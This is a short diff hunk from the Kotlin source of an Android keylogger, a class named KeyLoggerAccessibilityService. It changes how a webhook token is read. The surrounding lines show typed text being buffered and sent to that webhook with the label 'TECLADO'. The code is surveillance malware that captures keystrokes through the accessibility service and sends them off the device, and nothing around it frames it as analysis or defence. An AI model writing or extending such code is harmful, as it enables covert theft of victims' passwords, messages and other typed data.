@@ -92,7 +92,7 @@ class KeyLoggerAccessibilityService : AccessibilityService() {
         buffer.setLength(0)
         changeCount = 0
         lastText = ""
-        val token = Store.get(this, Store.KEY_WEBHOOK)
+        val token = Store.getWebhook(this)
         if (token.isBlank()) return
         scope.launch {
             Webhook.send(token, "⌨️ TECLADO:\n" + payload)
